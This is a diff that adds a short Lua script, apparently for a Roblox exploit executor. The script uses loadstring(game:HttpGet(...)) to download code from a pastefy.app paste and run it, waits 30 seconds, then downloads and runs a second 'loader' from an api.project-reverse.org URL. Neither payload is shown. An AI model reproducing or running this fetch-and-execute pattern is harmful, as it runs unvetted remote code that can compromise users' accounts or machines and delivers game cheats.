@@ -1,0 +1,5 @@
+loadstring(game:HttpGet("https://pastefy.app/iy4R1zpI/raw"))()
+
+wait(30)
+
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjI1YTk0NTE2LWUwNTQtNGE3MC04OWRhLTU1Mzg4MDFhYmUwNCIsImtpbmQiOiJsb2FkZXIifQ"))()
